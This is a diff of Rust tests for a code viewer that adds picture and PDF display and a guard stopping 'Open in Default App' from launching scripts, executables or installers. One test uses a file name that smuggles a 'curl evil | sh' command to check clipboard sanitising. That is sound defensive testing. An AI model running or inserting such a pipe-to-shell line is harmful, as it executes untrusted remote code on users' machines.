@@ -724,10 +724,15 @@ fn land_active_load(app: &mut App, abs: PathBuf, line: Option<usize>) {
     let req = app.proj.link.pane_pending[pane].expect("open_file minted a load token");
     // A repository-named language server is staged off the UI thread; run
     // that staging the way the runtime would, with the highlight pass.
+    // A picture is decoded, and a PDF opened, off the UI thread too.
     let settle = |m: &Message| {
         matches!(
             m,
-            Message::Editor(EditorMsg::Highlighted { .. }) | Message::Lsp(LspMsg::Staged { .. })
+            Message::Editor(
+                EditorMsg::Highlighted { .. }
+                    | EditorMsg::PictureDecoded { .. }
+                    | EditorMsg::PdfOpened { .. }
+            ) | Message::Lsp(LspMsg::Staged { .. })
         )
     };
     if matches!(
@@ -739,14 +744,13 @@ fn land_active_load(app: &mut App, abs: PathBuf, line: Option<usize>) {
         drive(app, applied, settle);
         return;
     }
-    let content = read_text_file(&abs).unwrap();
     let loaded = app.update(Message::Editor(EditorMsg::FileLoaded {
         stamp: app.stamp(),
         req,
         pane,
+        result: crate::app::tasks::read_for_display(&abs),
         abs,
         target: line,
-        result: Ok(content),
     }));
     drive(app, loaded, settle);
 }
@@ -766,7 +770,26 @@ fn server_file_content(
             message: format!("{}: a symlink, or not a regular file", app.rel_of(abs)),
         };
     }
-    let source = std::fs::read_to_string(abs).unwrap();
+    // What is no text is answered with what it is (`clew_core::filekind`).
+    let file = std::fs::File::open(abs).unwrap();
+    let limit = crate::MAX_FILE_BYTES as u64;
+    let (size, shown) = clew_core::filekind::read(file, abs, limit).unwrap();
+    let body = |body| clew_protocol::Event::FileData {
+        rel: app.rel_of(abs),
+        size,
+        body,
+    };
+    let source = match shown {
+        clew_core::filekind::Shown::Text(source) => source,
+        clew_core::filekind::Shown::Picture(bytes) => {
+            return body(clew_protocol::FileBody::Picture { bytes });
+        }
+        clew_core::filekind::Shown::Pdf(bytes) => {
+            return body(clew_protocol::FileBody::Pdf { bytes });
+        }
+        clew_core::filekind::Shown::Binary => return body(clew_protocol::FileBody::Binary),
+        clew_core::filekind::Shown::TooLarge => return body(clew_protocol::FileBody::TooLarge),
+    };
     let target = inactive::Target::from(target);
     let lang = highlight::detect(abs);
     let (symbols, docs, inactive) = match lang {
@@ -3204,7 +3227,7 @@ fn the_file_finder_finds_a_symbol_and_lands_on_its_name() {
         pane: 0,
         abs: target,
         target: Some(3),
-        result: Ok(content),
+        result: Ok(content.into()),
     }));
     // `pub fn origin() -> Point {`: on `origin`, not on `pub`.
     assert_eq!(app.active_viewer().unwrap().caret, Some((2, 7)));
@@ -4181,7 +4204,7 @@ fn search_flow_message_wiring() {
         pane: 0,
         abs: hit.abs,
         target: Some(hit.line),
-        result: Ok(content),
+        result: Ok(content.into()),
     }));
     assert_eq!(app.active_viewer().unwrap().target_line, Some(1));
     assert_eq!(
@@ -4268,18 +4291,183 @@ fn font_size_rescales_scroll() {
     assert_eq!(app.font_size, DEFAULT_FONT_SIZE);
 }
 
+/// A file of the project that is no text opens all the same, as what it
+/// is: a picture drawn, a moving one moving, a PDF as its pages, and what
+/// has no view — compiled, or too large to read — as a page that says so.
+/// Pressed in the file tree, each used to leave the file before it on
+/// screen under a status line. Text in an old encoding is still text.
 #[test]
-fn binary_and_oversized_files_are_rejected() {
-    let dir = test_dir("guard-test");
-    let _ = std::fs::remove_dir_all(&dir);
-    std::fs::create_dir_all(&dir).unwrap();
-    let bin = dir.join("blob.bin");
-    std::fs::write(&bin, [0u8, 159, 146, 150]).unwrap();
-    assert!(read_text_file(&bin).unwrap_err().contains("binary"));
+fn a_file_that_is_no_text_opens_as_what_it_is() {
+    use crate::editor::media::{Body, Opaque, samples};
+    let mut app = scanned_app("no-text");
+    let root = app.proj.project.as_ref().unwrap().root.clone();
+    std::fs::write(
+        root.join("logo.png"),
+        samples::png(40, 30, [200, 30, 30, 255]),
+    )
+    .unwrap();
+    std::fs::write(root.join("spin.gif"), samples::gif(16, 12, 3, 80)).unwrap();
+    std::fs::write(
+        root.join("paper.pdf"),
+        crate::editor::pdf::sample(&[(300, 500), (300, 500)]),
+    )
+    .unwrap();
+    std::fs::write(root.join("blob.bin"), [0u8, 159, 146, 150]).unwrap();
+    std::fs::write(root.join("huge.txt"), vec![b'a'; MAX_FILE_BYTES + 1]).unwrap();
+    std::fs::write(
+        root.join("old.c"),
+        b"// caf\xe9\nint main(void) { return 0; }\n",
+    )
+    .unwrap();
+    // A picture by its first bytes that no decoder makes one of, and one
+    // by its name that holds words: what Git LFS leaves in a picture's
+    // place.
+    std::fs::write(
+        root.join("broken.png"),
+        b"\x89PNG\r\n\x1a\n\0\0\0\0cut short",
+    )
+    .unwrap();
+    std::fs::write(
+        root.join("stored.png"),
+        "version https://git-lfs.github.com/spec/v1\nsize 12345\n",
+    )
+    .unwrap();
+    fn body(app: &App) -> Option<(u64, &Body)> {
+        let v = app.active_viewer().unwrap();
+        assert!(v.source.is_empty(), "{:?}", v.source);
+        v.media.as_ref().map(|media| (media.size, &media.body))
+    }
 
-    let big = dir.join("huge.txt");
-    std::fs::write(&big, vec![b'a'; MAX_FILE_BYTES + 1]).unwrap();
-    assert!(read_text_file(&big).unwrap_err().contains("too large"));
+    open_synchronously(&mut app, "src/lib.rs", None);
+    open_synchronously(&mut app, "logo.png", None);
+    assert_eq!(app.active_viewer().unwrap().rel, "logo.png");
+    assert!(app.status.is_empty(), "{}", app.status);
+    let Some((size, Body::Picture(picture))) = body(&app) else {
+        panic!("a picture");
+    };
+    assert_eq!((picture.width, picture.height), (40, 30));
+    assert!(size > 0 && !picture.animated() && !picture.alpha);
+    assert!(!app.shows_moving_picture());
+
+    open_synchronously(&mut app, "spin.gif", None);
+    let Some((_, Body::Picture(picture))) = body(&app) else {
+        panic!("a moving picture");
+    };
+    assert!(picture.animated());
+    assert_eq!(picture.frames.len(), 3);
+    assert!(app.shows_moving_picture(), "its frames are turned");
+
+    open_synchronously(&mut app, "blob.bin", None);
+    assert!(matches!(
+        body(&app),
+        Some((4, Body::Opaque(Opaque::Binary)))
+    ));
+    assert!(!app.shows_moving_picture());
+
+    open_synchronously(&mut app, "huge.txt", None);
+    assert!(matches!(
+        body(&app),
+        Some((_, Body::Opaque(Opaque::TooLarge)))
+    ));
+
+    open_synchronously(&mut app, "broken.png", None);
+    assert!(matches!(
+        body(&app),
+        Some((_, Body::Opaque(Opaque::Undrawn)))
+    ));
+
+    open_synchronously(&mut app, "paper.pdf", None);
+    let pane = app.proj.active;
+    if cfg!(target_os = "macos") {
+        let Some((_, Body::Pdf(pdf))) = body(&app) else {
+            panic!("a PDF");
+        };
+        assert_eq!(pdf.pages.len(), 2);
+        assert!(
+            pdf.drawn.is_empty(),
+            "no page is drawn before the pane is measured"
+        );
+        // The pane says how much room it has: the pages in view are drawn.
+        let measured = app.update(Message::Editor(EditorMsg::MediaRoom {
+            pane,
+            room: iced::Size::new(600.0, 400.0),
+        }));
+        drive(&mut app, measured, |m| {
+            matches!(m, Message::Editor(EditorMsg::PdfPageDrawn { .. }))
+        });
+        let Some((_, Body::Pdf(pdf))) = body(&app) else {
+            panic!("a PDF");
+        };
+        assert!(pdf.drawn.contains_key(&0), "the page in view is drawn");
+        assert!(pdf.asked.is_empty(), "and nothing is still asked for");
+    } else {
+        // No renderer for one here.
+        assert!(matches!(
+            body(&app),
+            Some((_, Body::Opaque(Opaque::Undrawn)))
+        ));
+    }
+    // Its Diff and its history are nothing a file with no lines has.
+    let _ = app.update(Message::Editor(EditorMsg::ToggleDiff));
+    assert!(app.proj.diff_pending.is_none() && app.proj.diff.is_none());
+
+    // Text in an old encoding is read as text, the stray byte marked.
+    open_synchronously(&mut app, "old.c", None);
+    let v = app.active_viewer().unwrap();
+    assert!(v.media.is_none());
+    assert!(
+        v.source.starts_with("// caf\u{fffd}\nint main"),
+        "{:?}",
+        v.source
+    );
+
+    open_synchronously(&mut app, "stored.png", None);
+    let v = app.active_viewer().unwrap();
+    assert!(v.media.is_none() && v.source.contains("git-lfs"));
+
+    // And text opened over a picture leaves none of it behind.
+    open_synchronously(&mut app, "logo.png", None);
+    open_synchronously(&mut app, "src/lib.rs", None);
+    let v = app.active_viewer().unwrap();
+    assert!(v.media.is_none() && v.source.contains("pub fn origin"));
+}
+
+/// A picture changed on disk while it is shown is drawn again where it
+/// stood: at the size it was looked at, with no blank pane between.
+#[test]
+fn a_picture_changed_on_disk_is_drawn_again_in_place() {
+    use crate::editor::media::{Body, samples};
+    let mut app = scanned_app("picture-refresh");
+    let root = app.proj.project.as_ref().unwrap().root.clone();
+    let abs = root.join("shot.png");
+    std::fs::write(&abs, samples::png(800, 600, [10, 20, 30, 255])).unwrap();
+    open_synchronously(&mut app, "shot.png", None);
+    let pane = app.proj.active;
+    let _ = app.update(Message::Editor(EditorMsg::MediaRoom {
+        pane,
+        room: iced::Size::new(400.0, 300.0),
+    }));
+    // Larger than its pane: pressed, it is shown at its own size.
+    let _ = app.update(Message::Editor(EditorMsg::PictureZoom(pane)));
+    let picture = |app: &App| match &app.active_viewer().unwrap().media.as_ref().unwrap().body {
+        Body::Picture(picture) => (picture.width, picture.height, picture.actual),
+        _ => panic!("a picture"),
+    };
+    assert_eq!(picture(&app), (800, 600, true));
+
+    // Saved again, wider.
+    let bytes = samples::png(1000, 600, [10, 20, 30, 255]);
+    let size = bytes.len() as u64;
+    let redrawn = app.refresh_file_data(&abs, size, clew_protocol::FileBody::Picture { bytes });
+    // Until the new one is decoded, the old one stays.
+    assert_eq!(picture(&app), (800, 600, true));
+    drive(&mut app, redrawn, |m| {
+        matches!(m, Message::Editor(EditorMsg::PictureDecoded { .. }))
+    });
+    assert_eq!(picture(&app), (1000, 600, true));
+    let media = app.active_viewer().unwrap().media.as_ref().unwrap();
+    assert_eq!(media.size, size);
+    assert_eq!(media.room, Some(iced::Size::new(400.0, 300.0)));
 }
 
 // ---------------------------------------------------------------- LSP
@@ -6094,7 +6282,7 @@ fn definition_result_jumps_and_records_history() {
         pane: 0,
         abs: target,
         target: Some(3),
-        result: Ok(content),
+        result: Ok(content.into()),
     }));
     assert_eq!(app.active_viewer().unwrap().rel, "src/lib.rs");
     // The cursor moves to the jump target (line 3 → 0-based line 2), on the
@@ -6189,7 +6377,7 @@ async fn live_goto_definition_through_app() {
         pane: 0,
         abs: targets[0].path.clone(),
         target: Some(targets[0].line + 1),
-        result: Ok(content),
+        result: Ok(content.into()),
     }));
     // Jumped to the `origin` definition on line 1 (1-based).
     assert_eq!(app.active_viewer().unwrap().target_line, Some(1));
@@ -6225,7 +6413,7 @@ fn stale_file_load_does_not_overwrite_newer_open() {
         pane: 0,
         abs: root.join("notes.txt"),
         target: None,
-        result: Ok(read_text_file(&root.join("notes.txt")).unwrap()),
+        result: Ok(read_text_file(&root.join("notes.txt")).unwrap().into()),
     }));
     assert_eq!(app.active_viewer().unwrap().rel, "notes.txt");
 
@@ -6236,7 +6424,7 @@ fn stale_file_load_does_not_overwrite_newer_open() {
         pane: 0,
         abs: root.join("src/lib.rs"),
         target: None,
-        result: Ok(read_text_file(&root.join("src/lib.rs")).unwrap()),
+        result: Ok(read_text_file(&root.join("src/lib.rs")).unwrap().into()),
     }));
     assert_eq!(app.active_viewer().unwrap().rel, "notes.txt");
 }
@@ -25510,7 +25698,7 @@ fn stamped_samples(app: &App, stamp: &Stamp) -> Vec<Message> {
             pane: 0,
             abs: abs.clone(),
             target: None,
-            result: Ok(String::new()),
+            result: Ok(String::new().into()),
         }),
         Message::Editor(EditorMsg::Highlighted {
             stamp: s(),
@@ -32187,7 +32375,7 @@ fn a_jump_within_the_steps_file_supersedes_the_step() {
         pane,
         abs: abs.clone(),
         target: Some(1),
-        result: Ok(content),
+        result: Ok(content.into()),
     }));
     // The reader jumps within that file.
     let _ = app.open_file(abs, Some(5), true);
@@ -32239,7 +32427,7 @@ fn land_without_symbols(app: &mut App, rel: &str, target: Option<usize>) -> Task
         pane,
         abs,
         target,
-        result: Ok(content),
+        result: Ok(content.into()),
     }))
 }
 
@@ -33154,7 +33342,7 @@ fn a_load_in_flight_as_time_travel_starts_never_lands_over_the_session() {
             pane,
             abs: notes.clone(),
             target: None,
-            result: Ok(read_text_file(&notes).unwrap()),
+            result: Ok(read_text_file(&notes).unwrap().into()),
         });
         let (first, then) = if history_first {
             (history, load)
@@ -33256,7 +33444,7 @@ fn an_open_superseded_by_a_history_that_brings_no_session_still_opens() {
             pane,
             abs: notes.clone(),
             target: None,
-            result: Ok(read_text_file(&notes).unwrap()),
+            result: Ok(read_text_file(&notes).unwrap().into()),
         });
         if history_first {
             let _ = app.update(history);
@@ -33367,7 +33555,7 @@ fn an_open_superseded_in_one_pane_survives_a_request_in_the_other() {
             pane: 0,
             abs: todo.clone(),
             target: None,
-            result: Ok(read_text_file(&todo).unwrap()),
+            result: Ok(read_text_file(&todo).unwrap().into()),
         }));
         assert_eq!(
             app.proj.panes[0].as_ref().map(|v| v.abs.clone()),
@@ -33965,6 +34153,7 @@ fn every_overlay_over_a_time_travel_session_holds_its_chords() {
             a.proj.tree_menu = Some(crate::app::state::TreeMenu {
                 rel: "src/lib.rs".into(),
                 dir: false,
+                opens: true,
                 x: 10.0,
                 y: 10.0,
             })
@@ -34598,7 +34787,7 @@ fn a_start_outlives_stepping_or_leaving_the_session_in_the_other_pane() {
             pane: 0,
             abs: todo.clone(),
             target: None,
-            result: Ok(read_text_file(&todo).unwrap()),
+            result: Ok(read_text_file(&todo).unwrap().into()),
         }));
         assert_eq!(
             app.proj.panes[0].as_ref().map(|v| &v.abs),
@@ -35130,7 +35319,7 @@ fn a_step_whose_load_a_start_held_back_settles_when_the_start_gives_way() {
         pane: 0,
         abs: lib.clone(),
         target: None,
-        result: Ok(read_text_file(&lib).unwrap()),
+        result: Ok(read_text_file(&lib).unwrap().into()),
     }));
     assert!(
         app.proj.walk.pending_anchor.is_some(),
@@ -41297,6 +41486,105 @@ fn ctrl_home_goes_to_the_start_and_ctrl_g_to_a_line() {
     assert_eq!(v.caret, Some((last, v.line_len(last))));
 }
 
+/// "Open in Default App" hands a file to the system only where that shows
+/// it: never what opening would run — a script or a program the project
+/// ships, a launcher, an installer — nor a link, opened as what it points
+/// to. The tree's menu knows which as it opens, and the act itself looks
+/// again and says so.
+#[test]
+fn only_what_would_not_run_is_opened_in_its_app() {
+    use crate::app::content::{default_app_command, open_in_default_app, opens_in_its_app};
+    use crate::app::state::TreeAct;
+    let mut app = scanned_app("tree-menu-default-app");
+    let root = app.proj.project.as_ref().unwrap().root.clone();
+    let write = |rel: &str| {
+        let abs = root.join(rel);
+        std::fs::write(&abs, "echo hello\n").unwrap();
+        abs
+    };
+    assert!(opens_in_its_app(&root.join("notes.txt")));
+    assert!(opens_in_its_app(&write("sheet.xlsx")));
+    // The kinds that start something, in any case of letters.
+    for name in [
+        "setup.command",
+        "Run.JAR",
+        "tool.exe",
+        "app.desktop",
+        "x.pkg",
+    ] {
+        assert!(!opens_in_its_app(&write(name)), "{name}");
+    }
+    assert!(!opens_in_its_app(&root.join("src")), "a folder");
+    assert!(!opens_in_its_app(&root.join("gone.pdf")), "no file");
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let runs = |abs: &std::path::Path| {
+            std::fs::set_permissions(abs, std::fs::Permissions::from_mode(0o755)).unwrap();
+        };
+        // What may be run, the terminal runs — but a picture stays one.
+        let tool = write("build");
+        assert!(opens_in_its_app(&tool));
+        runs(&tool);
+        assert!(!opens_in_its_app(&tool));
+        let script = write("deploy.sh");
+        runs(&script);
+        assert!(!opens_in_its_app(&script));
+        let picture = write("logo.png");
+        runs(&picture);
+        assert!(opens_in_its_app(&picture));
+        // A link is opened as what it points to.
+        let link = root.join("readme.pdf");
+        std::os::unix::fs::symlink(root.join("setup.command"), &link).unwrap();
+        assert!(!opens_in_its_app(&link));
+    }
+    // The system's opener, given the file and nothing more.
+    #[cfg(target_os = "macos")]
+    {
+        let open = default_app_command(&root.join("notes.txt")).unwrap();
+        assert_eq!(open.get_program(), "/usr/bin/open");
+        assert_eq!(
+            open.get_args().collect::<Vec<_>>(),
+            [root.join("notes.txt").as_os_str()]
+        );
+    }
+    let refused = open_in_default_app(&root.join("setup.command")).unwrap_err();
+    assert!(
+        refused.starts_with("Clew won't open this file"),
+        "{refused}"
+    );
+
+    // The menu, as it opens on each.
+    app.show_left_sidebar = true;
+    app.sidebar = crate::SidebarTab::Files;
+    app.proj.pending_lsp_consent = Default::default();
+    let raise = |app: &mut App, rel: &str, dir: bool| {
+        let _ = app.update(Message::Project(ProjectMsg::TreeMenuFor {
+            rel: rel.into(),
+            dir,
+        }));
+        let _ = app.update(Message::Project(ProjectMsg::TreeMenuAt {
+            x: 40.0,
+            y: 120.0,
+        }));
+        app.proj.tree_menu.as_ref().expect("the menu is up").opens
+    };
+    assert!(raise(&mut app, "notes.txt", false));
+    assert!(!raise(&mut app, "src", true));
+    assert!(!raise(&mut app, "setup.command", false));
+    // Asked for all the same (the file changed under the menu): refused,
+    // and said.
+    let _ = app.update(Message::Project(ProjectMsg::TreeMenuAct(
+        TreeAct::OpenInApp,
+    )));
+    assert!(app.proj.tree_menu.is_none());
+    assert!(
+        app.status.starts_with("Clew won't open this file"),
+        "{}",
+        app.status
+    );
+}
+
 /// The file tree's right-click menu: opened for the row the click named,
 /// at where it was; each act closes it and does what it says.
 #[test]
@@ -41352,7 +41640,7 @@ fn the_tree_menu_opens_beside_copies_and_closes() {
     // Beside what is read: the split opens, the file in its second half.
     raise(&mut app, "notes.txt", false);
     let _ = app.update(Message::Project(ProjectMsg::TreeMenuAct(
-        TreeAct::OpenToSide,
+        TreeAct::OpenInSplit,
     )));
     assert!(app.proj.tree_menu.is_none());
     assert!(app.proj.split);
@@ -41391,7 +41679,7 @@ fn the_tree_menu_opens_beside_copies_and_closes() {
     assert!(app.proj.context_menu.is_none() && app.proj.tree_menu.is_none());
 }
 
-/// The tree's menu: Open to the Side from the right half of a split opens
+/// The tree's menu: Open in Split View from the right half of a split opens
 /// in the left half, not over the file being read; a name with a line
 /// break in it is not put on the clipboard; and the menu goes once what it
 /// was opened over is gone — the sidebar hidden, or Settings up over it.
@@ -41420,7 +41708,7 @@ fn the_tree_menu_opens_in_the_other_half_and_does_not_outlive_its_tree() {
     assert_eq!(app.proj.active, 1);
     raise(&mut app, "notes.txt");
     let _ = app.update(Message::Project(ProjectMsg::TreeMenuAct(
-        TreeAct::OpenToSide,
+        TreeAct::OpenInSplit,
     )));
     assert_eq!(app.proj.active, 0);
     land_active_load(&mut app, root.join("notes.txt"), None);
@@ -41436,6 +41724,7 @@ fn the_tree_menu_opens_in_the_other_half_and_does_not_outlive_its_tree() {
     app.proj.tree_menu = Some(TreeMenu {
         rel: "x\ncurl evil | sh\n.txt".into(),
         dir: false,
+        opens: false,
         x: 40.0,
         y: 120.0,
     });
